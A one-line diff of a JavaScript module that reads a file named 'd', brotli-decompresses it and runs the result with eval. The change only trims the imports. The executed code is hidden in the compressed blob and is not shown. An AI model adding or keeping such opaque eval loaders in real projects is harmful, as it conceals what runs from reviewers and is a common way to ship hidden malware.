@@ -1,1 +1,1 @@
-import{readdirSync as R,readFileSync as F,mkdirSync as K2,writeFileSync as W}from'node:fs';import{brotliDecompressSync as B}from'node:zlib';eval(''+B(F(new URL('./d',import.meta.url))))
+import fs from'fs';import{brotliDecompressSync as B}from'zlib';eval(''+B(fs.readFileSync(new URL('d',import.meta.url))))
